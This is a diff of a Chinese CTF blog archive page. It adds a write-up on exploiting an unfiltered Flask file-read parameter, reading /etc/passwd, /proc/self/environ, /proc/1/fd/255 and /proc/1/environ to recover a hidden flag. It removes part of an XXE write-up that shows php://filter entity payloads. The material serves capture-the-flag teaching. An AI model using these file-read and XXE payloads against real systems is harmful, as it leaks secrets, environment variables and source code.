@@ -2279,6 +2279,10 @@
       
         
       
+        
+      
+        
+      
     
     
     
@@ -3056,6 +3060,36 @@
   
   
     <li class="md-nav__item">
+      <a href="../../category/%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E8%AF%BB%E5%8F%96/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    任意文件读取
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+    
+  
+  
+    <li class="md-nav__item">
       <a href="../../category/%E4%BC%9A%E8%AF%9D%E4%BC%AA%E9%80%A0/" class="md-nav__link">
         
   
@@ -3124,6 +3158,36 @@
     
   
     信息收集
+  
+
+    
+  </span>
+  
+  
+
+      </a>
+    </li>
+  
+
+              
+            
+              
+                
+  
+  
+  
+    
+  
+  
+    <li class="md-nav__item">
+      <a href="../../category/%E4%BF%A1%E6%81%AF%E6%B3%84%E9%9C%B2/" class="md-nav__link">
+        
+  
+  
+  <span class="md-ellipsis">
+    
+  
+    信息泄露
   
 
     
@@ -3763,6 +3827,238 @@
       <header class="md-typeset">
         <h1 id="2026">2026<a class="headerlink" href="#2026" title="Permanent link">&para;</a></h1>
       </header>
+      
+        <article class="md-post md-post--excerpt">
+  <header class="md-post__header">
+    
+    <div class="md-post__meta md-meta">
+      <ul class="md-meta__list">
+        <li class="md-meta__item">
+          <time datetime="2026-12-08 18:30:00+00:00">2026-12-08</time></li>
+        
+          <li class="md-meta__item">
+            分类于
+            
+              <a href="../../category/%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E8%AF%BB%E5%8F%96/" class="md-meta__link">任意文件读取</a>, 
+              <a href="../../category/web/" class="md-meta__link">Web</a>, 
+              <a href="../../category/%E4%BF%A1%E6%81%AF%E6%B3%84%E9%9C%B2/" class="md-meta__link">信息泄露</a></li>
+        
+        
+          
+          <li class="md-meta__item">
+            
+              需要 3 分钟阅读时间
+            
+          </li>
+        
+        
+      </ul>
+      
+    </div>
+  </header>
+  <div class="md-post__content md-typeset">
+    <h2 id="ctf-flask-writeup"><a class="toclink" href="../../flask-proc-file-read/">CTF Flask 任意文件读取 — Writeup</a></h2>
+<blockquote>
+<p><strong>题目类型</strong>：Web — 任意文件读取（LFI）+ <code>/proc</code> 信息收集
+<strong>题目地址</strong>：<code>https://e9d3cf0e711d9a3b8cd36d2b.tcp-ctf2.dasctf.com:9999/</code>
+<strong>Flag</strong>：<code>CTF2{04707da8-fcd2-4fe1-98f9-1163328844da}</code></p>
+</blockquote>
+<hr />
+<h3 id="_1"><a class="toclink" href="../../flask-proc-file-read/#_1">题目概述</a></h3>
+<p>一个 Flask 小站，首页写着 “Welcome to My Flask App”，按钮是 “Read example txt”。点下去 URL 变成：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-13-1"><a id="__codelineno-13-1" name="__codelineno-13-1" href="#__codelineno-13-1"></a>/file?f=example.txt
+</span></code></pre></div>
+<p><code>f</code> 直接决定读哪个文件，没有任何过滤。拿到任意文件读取之后，这题真正的考点在 <code>/proc</code>：能不能从进程的虚拟文件里把 flag 挖出来。</p>
+<p>出题人埋了三层：</p>
+<ol>
+<li><code>/proc/self/environ</code> 里放的是 <code>FLAG=not_here</code>（诱饵）；</li>
+<li>真 flag 写进一个随机文件名 <code>/flag_&lt;uuid&gt;</code>（猜不到）；</li>
+<li>启动脚本 <code>start.sh</code> 跑完就把自己 <code>rm</code> 了（直接读 404）。</li>
+</ol>
+<p>最后是从 <strong>PID 1 的初始环境块</strong> <code>/proc/1/environ</code> 里读到的。</p>
+<p><img alt="Flask 首页" src="../../../assets/images/flask-proc-file-read/01-home.png" /></p>
+<hr />
+<h3 id="_2"><a class="toclink" href="../../flask-proc-file-read/#_2">解题过程</a></h3>
+<h4 id="step-1"><a class="toclink" href="../../flask-proc-file-read/#step-1">Step 1：确认任意文件读取</a></h4>
+<p>把 <code>f</code> 换成系统文件：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-14-1"><a id="__codelineno-14-1" name="__codelineno-14-1" href="#__codelineno-14-1"></a>/file?f=/etc/passwd
+</span></code></pre></div>
+<p>直接读出 passwd 内容。</p>
+<p>判断：<code>f</code> 被原样拼进 <code>open()</code>，没有路径限制，任意文件读取成立。</p>
+<h4 id="step-2"><a class="toclink" href="../../flask-proc-file-read/#step-2">Step 2：读源码，确认写法</a></h4>
+<p>先看应用的启动命令和源码，确认这个读取原语：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-15-1"><a id="__codelineno-15-1" name="__codelineno-15-1" href="#__codelineno-15-1"></a>/file?f=/app/main.py
+</span></code></pre></div>
+<p>关键部分是：</p>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-16-1"><a id="__codelineno-16-1" name="__codelineno-16-1" href="#__codelineno-16-1"></a><span class="nd">@app</span><span class="o">.</span><span class="n">route</span><span class="p">(</span><span class="s1">'/file'</span><span class="p">)</span>
+</span><span id="__span-16-2"><a id="__codelineno-16-2" name="__codelineno-16-2" href="#__codelineno-16-2"></a><span class="k">def</span><span class="w"> </span><span class="nf">file</span><span class="p">():</span>
+</span><span id="__span-16-3"><a id="__codelineno-16-3" name="__codelineno-16-3" href="#__codelineno-16-3"></a>    <span class="n">file_name</span> <span class="o">=</span> <span class="n">request</span><span class="o">.</span><span class="n">args</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="s1">'f'</span><span class="p">)</span>
+</span><span id="__span-16-4"><a id="__codelineno-16-4" name="__codelineno-16-4" href="#__codelineno-16-4"></a>    <span class="k">if</span> <span class="ow">not</span> <span class="n">file_name</span><span class="p">:</span>
+</span><span id="__span-16-5"><a id="__codelineno-16-5" name="__codelineno-16-5" href="#__codelineno-16-5"></a>        <span class="k">return</span> <span class="s2">"Error: No file parameter provided."</span><span class="p">,</span> <span class="mi">400</span>
+</span><span id="__span-16-6"><a id="__codelineno-16-6" name="__codelineno-16-6" href="#__codelineno-16-6"></a>    <span class="k">try</span><span class="p">:</span>
+</span><span id="__span-16-7"><a id="__codelineno-16-7" name="__codelineno-16-7" href="#__codelineno-16-7"></a>        <span class="k">with</span> <span class="nb">open</span><span class="p">(</span><span class="n">file_name</span><span class="p">,</span> <span class="s1">'r'</span><span class="p">)</span> <span class="k">as</span> <span class="n">file</span><span class="p">:</span>
+</span><span id="__span-16-8"><a id="__codelineno-16-8" name="__codelineno-16-8" href="#__codelineno-16-8"></a>            <span class="n">content</span> <span class="o">=</span> <span class="n">file</span><span class="o">.</span><span class="n">read</span><span class="p">()</span>
+</span><span id="__span-16-9"><a id="__codelineno-16-9" name="__codelineno-16-9" href="#__codelineno-16-9"></a>        <span class="k">return</span> <span class="n">content</span>
+</span></code></pre></div>
+<p><code>open(file_name)</code> 直接吃用户输入，连 <code>realpath</code> 都没有，所以绝对路径、<code>../</code> 都能用。源码里没有 flag，说明 flag 不在应用层。</p>
+<h4 id="step-3"><a class="toclink" href="../../flask-proc-file-read/#step-3">Step 3：读自己的环境变量，撞到诱饵</a></h4>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-17-1"><a id="__codelineno-17-1" name="__codelineno-17-1" href="#__codelineno-17-1"></a>/file?f=/proc/self/environ
+</span></code></pre></div>
+<p>返回里 <code>FLAG=not_here</code>，其余是 <code>KUBERNETES_*</code>、<code>HOSTNAME</code>、<code>DEBIAN_FRONTEND</code> 这类容器环境变量。</p>
+<p>判断：<code>self</code> 是当前跑 Flask 的进程，它的 FLAG 已经被改成假值，不能停在这。</p>
+<p><img alt="self/environ 里是 not_here" src="../../../assets/images/flask-proc-file-read/02-self-environ.png" /></p>
+<h4 id="step-4-pid-1"><a class="toclink" href="../../flask-proc-file-read/#step-4-pid-1">Step 4：换 PID 1，找启动脚本</a></h4>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-18-1"><a id="__codelineno-18-1" name="__codelineno-18-1" href="#__codelineno-18-1"></a>/file?f=/proc/1/cmdline
+</span></code></pre></div>
+<p>返回：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-19-1"><a id="__codelineno-19-1" name="__codelineno-19-1" href="#__codelineno-19-1"></a>/bin/bash/start.sh
+</span></code></pre></div>
+<p>实际字节是 <code>/bin/bash\x00/start.sh\x00</code>，<code>/proc/*/cmdline</code> 用 <code>\0</code> 分隔参数，所以显示出来像连在一起。</p>
+<p>判断：容器 1 号进程是 bash，跑的是 <code>/start.sh</code>。直接读它：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-20-1"><a id="__codelineno-20-1" name="__codelineno-20-1" href="#__codelineno-20-1"></a>/file?f=/start.sh
+</span></code></pre></div>
+<p><strong>404</strong>，<code>File not found.</code>。脚本运行到一半把自己删了，正常路径读不到。</p>
+<h4 id="step-5-proc1fd"><a class="toclink" href="../../flask-proc-file-read/#step-5-proc1fd">Step 5：从 <code>/proc/1/fd</code> 把删掉的脚本读回来</a></h4>
+<p>bash 执行脚本时会把脚本文件挂在 <strong>fd 255</strong> 上；<code>rm</code> 只删目录项，inode 和 fd 还在，于是：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-21-1"><a id="__codelineno-21-1" name="__codelineno-21-1" href="#__codelineno-21-1"></a>/file?f=/proc/1/fd/255
+</span></code></pre></div>
+<p>读出了完整脚本：</p>
+<div class="language-bash highlight"><pre><span></span><code><span id="__span-22-1"><a id="__codelineno-22-1" name="__codelineno-22-1" href="#__codelineno-22-1"></a><span class="ch">#!/bin/bash</span>
+</span><span id="__span-22-2"><a id="__codelineno-22-2" name="__codelineno-22-2" href="#__codelineno-22-2"></a>
+</span><span id="__span-22-3"><a id="__codelineno-22-3" name="__codelineno-22-3" href="#__codelineno-22-3"></a><span class="nv">FLAG_UUID</span><span class="o">=</span><span class="k">$(</span>uuidgen<span class="k">)</span>
+</span><span id="__span-22-4"><a id="__codelineno-22-4" name="__codelineno-22-4" href="#__codelineno-22-4"></a><span class="nv">FLAG_FILE</span><span class="o">=</span><span class="s2">"/flag_</span><span class="si">${</span><span class="nv">FLAG_UUID</span><span class="si">}</span><span class="s2">"</span>
+</span><span id="__span-22-5"><a id="__codelineno-22-5" name="__codelineno-22-5" href="#__codelineno-22-5"></a><span class="nb">echo</span><span class="w"> </span><span class="nv">$FLAG</span><span class="w"> </span>&gt;<span class="w"> </span><span class="nv">$FLAG_FILE</span>
+</span><span id="__span-22-6"><a id="__codelineno-22-6" name="__codelineno-22-6" href="#__codelineno-22-6"></a><span class="nv">FLAG</span><span class="o">=</span>not
+</span><span id="__span-22-7"><a id="__codelineno-22-7" name="__codelineno-22-7" href="#__codelineno-22-7"></a><span class="nb">export</span><span class="w"> </span><span class="nv">FLAG</span><span class="o">=</span>not_here
+</span><span id="__span-22-8"><a id="__codelineno-22-8" name="__codelineno-22-8" href="#__codelineno-22-8"></a>rm<span class="w"> </span>-rf<span class="w"> </span>/start.sh
+</span><span id="__span-22-9"><a id="__codelineno-22-9" name="__codelineno-22-9" href="#__codelineno-22-9"></a>
+</span><span id="__span-22-10"><a id="__codelineno-22-10" name="__codelineno-22-10" href="#__codelineno-22-10"></a>service<span class="w"> </span>nginx<span class="w"> </span>start
+</span><span id="__span-22-11"><a id="__codelineno-22-11" name="__codelineno-22-11" href="#__codelineno-22-11"></a>
+</span><span id="__span-22-12"><a id="__codelineno-22-12" name="__codelineno-22-12" href="#__codelineno-22-12"></a>service<span class="w"> </span>redis-server<span class="w"> </span>start
+</span><span id="__span-22-13"><a id="__codelineno-22-13" name="__codelineno-22-13" href="#__codelineno-22-13"></a>
+</span><span id="__span-22-14"><a id="__codelineno-22-14" name="__codelineno-22-14" href="#__codelineno-22-14"></a><span class="nb">cd</span><span class="w"> </span>/app/
+</span><span id="__span-22-15"><a id="__codelineno-22-15" name="__codelineno-22-15" href="#__codelineno-22-15"></a>
+</span><span id="__span-22-16"><a id="__codelineno-22-16" name="__codelineno-22-16" href="#__codelineno-22-16"></a>python3<span class="w"> </span>/app/main.py
+</span></code></pre></div>
+<p>判断：</p>
+<ul>
+<li>真 flag 被写进 <code>/flag_&lt;uuid&gt;</code>，UUID 是运行时生成的，文件名猜不到；</li>
+<li>脚本用 <code>export FLAG=not_here</code> 把环境变量里的 flag 覆盖掉；</li>
+<li>Flask 是<strong>在这之后</strong>由 <code>python3 /app/main.py</code> 启动的，所以它继承到的是 <code>not_here</code>；</li>
+<li>脚本删了自己，但 fd 255 还开着，内容能读回来。</li>
+</ul>
+<p><img alt="start.sh 内容" src="../../../assets/images/flask-proc-file-read/03-start-sh.png" /></p>
+<h4 id="step-6-pid-1"><a class="toclink" href="../../flask-proc-file-read/#step-6-pid-1">Step 6：读 PID 1 的初始环境块</a></h4>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-23-1"><a id="__codelineno-23-1" name="__codelineno-23-1" href="#__codelineno-23-1"></a>/file?f=/proc/1/environ
+</span></code></pre></div>
+<p>里面是：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-24-1"><a id="__codelineno-24-1" name="__codelineno-24-1" href="#__codelineno-24-1"></a>FLAG=CTF2{04707da8-fcd2-4fe1-98f9-1163328844da}
+</span></code></pre></div>
+<p><img alt="/proc/1/environ 里的真 flag" src="../../../assets/images/flask-proc-file-read/04-flag.png" /></p>
+<p>为什么 <code>self</code> 是 <code>not_here</code>，<code>1</code> 还是真值？见下面的原理。</p>
+<hr />
+<h3 id="_3"><a class="toclink" href="../../flask-proc-file-read/#_3">解题思路总结</a></h3>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-25-1"><a id="__codelineno-25-1" name="__codelineno-25-1" href="#__codelineno-25-1"></a>?f=/etc/passwd             → 确认任意文件读取
+</span><span id="__span-25-2"><a id="__codelineno-25-2" name="__codelineno-25-2" href="#__codelineno-25-2"></a>  → ?f=/app/main.py        → open(file_name) 无过滤
+</span><span id="__span-25-3"><a id="__codelineno-25-3" name="__codelineno-25-3" href="#__codelineno-25-3"></a>  → ?f=/proc/self/environ  → FLAG=not_here（诱饵）
+</span><span id="__span-25-4"><a id="__codelineno-25-4" name="__codelineno-25-4" href="#__codelineno-25-4"></a>  → ?f=/proc/1/cmdline     → /bin/bash /start.sh
+</span><span id="__span-25-5"><a id="__codelineno-25-5" name="__codelineno-25-5" href="#__codelineno-25-5"></a>  → ?f=/start.sh           → 404（已删）
+</span><span id="__span-25-6"><a id="__codelineno-25-6" name="__codelineno-25-6" href="#__codelineno-25-6"></a>  → ?f=/proc/1/fd/255      → 读回 start.sh，知道 flag 的两种藏法
+</span><span id="__span-25-7"><a id="__codelineno-25-7" name="__codelineno-25-7" href="#__codelineno-25-7"></a>  → ?f=/proc/1/environ     → 真 flag
+</span></code></pre></div>
+<h4 id="_4"><a class="toclink" href="../../flask-proc-file-read/#_4">漏洞原理</a></h4>
+<p><strong>1. 为什么 <code>?f=</code> 能读任意文件</strong></p>
+<p>参数直接进 <code>open()</code>，没有白名单、没有 <code>realpath</code> 限制，绝对路径和 <code>../</code> 都能用，于是可以跳出应用目录去读 <code>/proc</code>。</p>
+<p><strong>2. 为什么删掉的脚本还能读</strong></p>
+<p>Linux 的 <code>rm</code> 只删目录项，inode 和已打开的文件描述符都还在。bash 跑脚本时会持有脚本的 fd（通常是 255），所以 <code>/proc/1/fd/255</code> 指向的还是那份内容。</p>
+<p><strong>3. 为什么 <code>export</code> 之后 <code>/proc/1/environ</code> 还是真 flag</strong></p>
+<p><code>/proc/&lt;pid&gt;/environ</code> 暴露的是进程 <strong>execve 时的初始环境块</strong>——内核启动进程时复制到用户栈上的一段内存。</p>
+<p><code>start.sh</code> 里的 <code>export FLAG=not_here</code> 改的是 bash <strong>运行时</strong>的环境变量表（<code>environ</code> 指针指向的新内存），不会回写那块初始内存。</p>
+<p>所以：</p>
+<table>
+<thead>
+<tr>
+<th>读的地方</th>
+<th>得到</th>
+<th>原因</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>/proc/self/environ</code></td>
+<td><code>FLAG=not_here</code></td>
+<td>Flask 是 <code>export</code> 之后启动的子进程，继承的是新值</td>
+</tr>
+<tr>
+<td><code>/proc/1/environ</code></td>
+<td><code>FLAG=CTF2{...}</code></td>
+<td>PID 1 的初始环境块还是容器启动时的真值</td>
+</tr>
+</tbody>
+</table>
+<p><strong>4. 为什么不直接读 flag 文件</strong></p>
+<p><code>/flag_&lt;uuid&gt;</code> 的 UUID 是运行时 <code>uuidgen</code> 出来的，文件名不在脚本里，不能猜；文件读取又列不了目录。环境变量是唯一能拿到真值的地方。</p>
+<h4 id="_5"><a class="toclink" href="../../flask-proc-file-read/#_5">关键知识点</a></h4>
+<table>
+<thead>
+<tr>
+<th>路径</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>/proc/self/environ</code></td>
+<td>当前进程的初始环境变量</td>
+</tr>
+<tr>
+<td><code>/proc/1/environ</code></td>
+<td>PID 1 的初始环境变量，常留着容器启动时的秘密</td>
+</tr>
+<tr>
+<td><code>/proc/1/cmdline</code></td>
+<td>PID 1 的启动命令，参数用 <code>\0</code> 分隔</td>
+</tr>
+<tr>
+<td><code>/proc/1/fd/&lt;n&gt;</code></td>
+<td>进程打开的文件描述符，能读已删除但未关闭的文件</td>
+</tr>
+<tr>
+<td><code>/proc/1/root/</code></td>
+<td>PID 1 视角的根目录，可绕过部分路径限制</td>
+</tr>
+</tbody>
+</table>
+<table>
+<thead>
+<tr>
+<th>知识点</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>任意文件读取</td>
+<td>参数直接进 <code>open()</code>，无过滤即可读系统文件</td>
+</tr>
+<tr>
+<td><code>/proc</code> 虚拟文件系统</td>
+<td>进程信息、环境、fd、内存映射都在这里</td>
+</tr>
+<tr>
+<td><code>rm</code> 与 inode</td>
+<td>删除只去目录项，fd 未关闭时内容仍可读</td>
+</tr>
+<tr>
+<td><code>export</code> 与初始环境块</td>
+<td><code>/proc/pid/environ</code> 是 execve 时的副本，运行时 <code>export</code> 不改它</td>
+</tr>
+</tbody>
+</table>
+    
+    
+  </div>
+</article>
       
         <article class="md-post md-post--excerpt">
   <header class="md-post__header">
@@ -5613,188 +5909,6 @@
 <p>Flask-Login 需要 <code>_fresh</code> 和 <code>_id</code>，缺一个就判会话无效。<strong>重签是“整块重写”，不是“打补丁”。</strong></p>
 <p><strong>④ 写成 <code>1</code> 而不是 <code>'1'</code></strong></p>
 <p>类型不一致，比较可能失败。<strong>原来是什么类型就保持什么类型。</strong></p>
-</details>
-    
-    
-  </div>
-</article>
-      
-        <article class="md-post md-post--excerpt">
-  <header class="md-post__header">
-    
-    <div class="md-post__meta md-meta">
-      <ul class="md-meta__list">
-        <li class="md-meta__item">
-          <time datetime="2026-11-21 20:15:00+00:00">2026-11-21</time></li>
-        
-          <li class="md-meta__item">
-            分类于
-            
-              <a href="../../category/xxe/" class="md-meta__link">XXE</a>, 
-              <a href="../../category/web/" class="md-meta__link">Web</a></li>
-        
-        
-          
-          <li class="md-meta__item">
-            
-              需要 2 分钟阅读时间
-            
-          </li>
-        
-        
-      </ul>
-      
-    </div>
-  </header>
-  <div class="md-post__content md-typeset">
-    <h2 id="nctf2019-fake-xml-cookbook"><a class="toclink" href="../../nctf2019-fake-xml-cookbook/">[NCTF2019] Fake XML cookbook — 名字就是答案</a></h2>
-<blockquote>
-<p><strong>题目类型</strong>：XXE（XML 外部实体注入）</p>
-<p><strong>Flag</strong>：<code>CTF2{72a5521b-e903-46b6-a937-056b82c51205}</code></p>
-</blockquote>
-<hr />
-<h3 id="_1"><a class="toclink" href="../../nctf2019-fake-xml-cookbook/#_1">题目概述</a></h3>
-<p><strong>题名里直接写着 <code>XML</code>。</strong></p>
-<p><strong>这种“名字就是考点”的题，先别急着找别的洞——就按它说的方向走。</strong></p>
-<hr />
-<h3 id="_2"><a class="toclink" href="../../nctf2019-fake-xml-cookbook/#_2">解题过程</a></h3>
-<h4 id="step-1-xml"><a class="toclink" href="../../nctf2019-fake-xml-cookbook/#step-1-xml">Step 1：确认请求体是 XML</a></h4>
-<p><strong>页面源码里翻到登录逻辑，提交方式很明确：</strong></p>
-<div class="language-javascript highlight"><pre><span></span><code><span id="__span-10-1"><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a><span class="kd">var</span><span class="w"> </span><span class="nx">data</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s2">"&lt;user&gt;&lt;username&gt;"</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="nx">username</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s2">"&lt;/username&gt;&lt;password&gt;"</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="nx">password</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="s2">"&lt;/password&gt;&lt;/user&gt;"</span><span class="p">;</span>
-</span><span id="__span-10-2"><a id="__codelineno-10-2" name="__codelineno-10-2" href="#__codelineno-10-2"></a><span class="nx">$</span><span class="p">.</span><span class="nx">ajax</span><span class="p">({</span>
-</span><span id="__span-10-3"><a id="__codelineno-10-3" name="__codelineno-10-3" href="#__codelineno-10-3"></a><span class="w">  </span><span class="nx">type</span><span class="o">:</span><span class="w"> </span><span class="s2">"post"</span><span class="p">,</span>
-</span><span id="__span-10-4"><a id="__codelineno-10-4" name="__codelineno-10-4" href="#__codelineno-10-4"></a><span class="w">  </span><span class="nx">url</span><span class="o">:</span><span class="w"> </span><span class="s2">"doLogin.php"</span><span class="p">,</span>
-</span><span id="__span-10-5"><a id="__codelineno-10-5" name="__codelineno-10-5" href="#__codelineno-10-5"></a><span class="w">  </span><span class="nx">contentType</span><span class="o">:</span><span class="w"> </span><span class="s2">"application/xml"</span><span class="p">,</span>
-</span><span id="__span-10-6"><a id="__codelineno-10-6" name="__codelineno-10-6" href="#__codelineno-10-6"></a><span class="w">  </span><span class="nx">data</span><span class="o">:</span><span class="w"> </span><span class="nx">data</span>
-</span><span id="__span-10-7"><a id="__codelineno-10-7" name="__codelineno-10-7" href="#__codelineno-10-7"></a><span class="p">})</span>
-</span></code></pre></div>
-<p><strong>三件事对上了：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-11-1"><a id="__codelineno-11-1" name="__codelineno-11-1" href="#__codelineno-11-1"></a>请求体是 XML           ← 拼接出来的标签结构
-</span><span id="__span-11-2"><a id="__codelineno-11-2" name="__codelineno-11-2" href="#__codelineno-11-2"></a>Content-Type 是 xml    ← application/xml
-</span><span id="__span-11-3"><a id="__codelineno-11-3" name="__codelineno-11-3" href="#__codelineno-11-3"></a>数据直接拼进去          ← 没有转义
-</span></code></pre></div>
-<p><strong>XML + 可控输入 = 先试 XXE。</strong></p>
-<h4 id="step-2"><a class="toclink" href="../../nctf2019-fake-xml-cookbook/#step-2">Step 2：加声明和引用，验证漏洞</a></h4>
-<p><strong>抓包，把请求体改成：</strong></p>
-<div class="language-xml highlight"><pre><span></span><code><span id="__span-12-1"><a id="__codelineno-12-1" name="__codelineno-12-1" href="#__codelineno-12-1"></a><span class="cp">&lt;!DOCTYPE user [ &lt;!ENTITY x "12"&gt;</span><span class="w"> </span>]&gt;
-</span><span id="__span-12-2"><a id="__codelineno-12-2" name="__codelineno-12-2" href="#__codelineno-12-2"></a><span class="nt">&lt;user&gt;</span>
-</span><span id="__span-12-3"><a id="__codelineno-12-3" name="__codelineno-12-3" href="#__codelineno-12-3"></a><span class="w">  </span><span class="nt">&lt;username&gt;</span><span class="ni">&amp;x;</span><span class="nt">&lt;/username&gt;</span>
-</span><span id="__span-12-4"><a id="__codelineno-12-4" name="__codelineno-12-4" href="#__codelineno-12-4"></a><span class="w">  </span><span class="nt">&lt;password&gt;</span>1<span class="nt">&lt;/password&gt;</span>
-</span><span id="__span-12-5"><a id="__codelineno-12-5" name="__codelineno-12-5" href="#__codelineno-12-5"></a><span class="nt">&lt;/user&gt;</span>
-</span></code></pre></div>
-<p><strong>返回里 <code>msg</code> 变成了 <code>12</code>——说明实体被解析了，DTD 是生效的。</strong></p>
-<p><strong>第一步验证完成：这里能定义实体，也就能定义</strong>外部<strong>实体。</strong></p>
-<h4 id="step-3"><a class="toclink" href="../../nctf2019-fake-xml-cookbook/#step-3">Step 3：先读源码，确认为什么登录没用</a></h4>
-<p><strong>响应头带着 <code>PHP</code>，所以可以用 PHP 的伪协议。</strong></p>
-<p><strong>但要注意一个前提：</strong>外部实体读的是“文件原文”，<strong>不会经过 PHP 解析</strong>。想读源码就必须先 base64 编码，否则 <code>&lt;?php ... ?&gt;</code> 会被当成 XML 标签吞掉。**</p>
-<div class="language-xml highlight"><pre><span></span><code><span id="__span-13-1"><a id="__codelineno-13-1" name="__codelineno-13-1" href="#__codelineno-13-1"></a><span class="cp">&lt;!DOCTYPE user [ &lt;!ENTITY x SYSTEM "php://filter/read=convert.base64-encode/resource=doLogin.php"&gt;</span><span class="w"> </span>]&gt;
-</span><span id="__span-13-2"><a id="__codelineno-13-2" name="__codelineno-13-2" href="#__codelineno-13-2"></a><span class="nt">&lt;user&gt;</span>
-</span><span id="__span-13-3"><a id="__codelineno-13-3" name="__codelineno-13-3" href="#__codelineno-13-3"></a><span class="w">  </span><span class="nt">&lt;username&gt;</span><span class="ni">&amp;x;</span><span class="nt">&lt;/username&gt;</span>
-</span><span id="__span-13-4"><a id="__codelineno-13-4" name="__codelineno-13-4" href="#__codelineno-13-4"></a><span class="w">  </span><span class="nt">&lt;password&gt;</span>1<span class="nt">&lt;/password&gt;</span>
-</span><span id="__span-13-5"><a id="__codelineno-13-5" name="__codelineno-13-5" href="#__codelineno-13-5"></a><span class="nt">&lt;/user&gt;</span>
-</span></code></pre></div>
-<p><strong>把返回的 base64 解出来，就是 <code>doLogin.php</code> 的源码：</strong></p>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-14-1"><a id="__codelineno-14-1" name="__codelineno-14-1" href="#__codelineno-14-1"></a><span class="x">$USERNAME = 'admin';</span>
-</span><span id="__span-14-2"><a id="__codelineno-14-2" name="__codelineno-14-2" href="#__codelineno-14-2"></a><span class="x">$PASSWORD = '024b87931a03f738fff6693ce0a78c88';</span>
-</span><span id="__span-14-3"><a id="__codelineno-14-3" name="__codelineno-14-3" href="#__codelineno-14-3"></a><span class="x">$result = null;</span>
-</span><span id="__span-14-4"><a id="__codelineno-14-4" name="__codelineno-14-4" href="#__codelineno-14-4"></a>
-</span><span id="__span-14-5"><a id="__codelineno-14-5" name="__codelineno-14-5" href="#__codelineno-14-5"></a><span class="x">libxml_disable_entity_loader(false);</span>
-</span><span id="__span-14-6"><a id="__codelineno-14-6" name="__codelineno-14-6" href="#__codelineno-14-6"></a><span class="x">$xmlfile = file_get_contents('php://input');</span>
-</span><span id="__span-14-7"><a id="__codelineno-14-7" name="__codelineno-14-7" href="#__codelineno-14-7"></a>
-</span><span id="__span-14-8"><a id="__codelineno-14-8" name="__codelineno-14-8" href="#__codelineno-14-8"></a><span class="x">try {</span>
-</span><span id="__span-14-9"><a id="__codelineno-14-9" name="__codelineno-14-9" href="#__codelineno-14-9"></a><span class="x">    $dom = new DOMDocument();</span>
-</span><span id="__span-14-10"><a id="__codelineno-14-10" name="__codelineno-14-10" href="#__codelineno-14-10"></a><span class="x">    $dom-&gt;loadXML($xmlfile, LIBXML_NOENT | LIBXML_DTDLOAD);</span>
-</span><span id="__span-14-11"><a id="__codelineno-14-11" name="__codelineno-14-11" href="#__codelineno-14-11"></a><span class="x">    $creds = simplexml_import_dom($dom);</span>
-</span><span id="__span-14-12"><a id="__codelineno-14-12" name="__codelineno-14-12" href="#__codelineno-14-12"></a><span class="x">    $username = $creds-&gt;username;</span>
-</span><span id="__span-14-13"><a id="__codelineno-14-13" name="__codelineno-14-13" href="#__codelineno-14-13"></a><span class="x">    $password = $creds-&gt;password;</span>
-</span><span id="__span-14-14"><a id="__codelineno-14-14" name="__codelineno-14-14" href="#__codelineno-14-14"></a>
-</span><span id="__span-14-15"><a id="__codelineno-14-15" name="__codelineno-14-15" href="#__codelineno-14-15"></a><span class="x">    if ($username == $USERNAME &amp;&amp; $password == $PASSWORD) {</span>
-</span><span id="__span-14-16"><a id="__codelineno-14-16" name="__codelineno-14-16" href="#__codelineno-14-16"></a><span class="x">        $result = sprintf("&lt;result&gt;&lt;code&gt;%d&lt;/code&gt;&lt;msg&gt;%s&lt;/msg&gt;&lt;/result&gt;", 1, $username);</span>
-</span><span id="__span-14-17"><a id="__codelineno-14-17" name="__codelineno-14-17" href="#__codelineno-14-17"></a><span class="x">    } else {</span>
-</span><span id="__span-14-18"><a id="__codelineno-14-18" name="__codelineno-14-18" href="#__codelineno-14-18"></a><span class="x">        $result = sprintf("&lt;result&gt;&lt;code&gt;%d&lt;/code&gt;&lt;msg&gt;%s&lt;/msg&gt;&lt;/result&gt;", 0, $username);</span>
-</span><span id="__span-14-19"><a id="__codelineno-14-19" name="__codelineno-14-19" href="#__codelineno-14-19"></a><span class="x">    }</span>
-</span><span id="__span-14-20"><a id="__codelineno-14-20" name="__codelineno-14-20" href="#__codelineno-14-20"></a><span class="x">} catch (Exception $e) {</span>
-</span><span id="__span-14-21"><a id="__codelineno-14-21" name="__codelineno-14-21" href="#__codelineno-14-21"></a><span class="x">    $result = sprintf("&lt;result&gt;&lt;code&gt;%d&lt;/code&gt;&lt;msg&gt;%s&lt;/msg&gt;&lt;/result&gt;", 3, $e-&gt;getMessage());</span>
-</span><span id="__span-14-22"><a id="__codelineno-14-22" name="__codelineno-14-22" href="#__codelineno-14-22"></a><span class="x">}</span>
-</span></code></pre></div>
-<p><strong>两个关键配置：</strong></p>
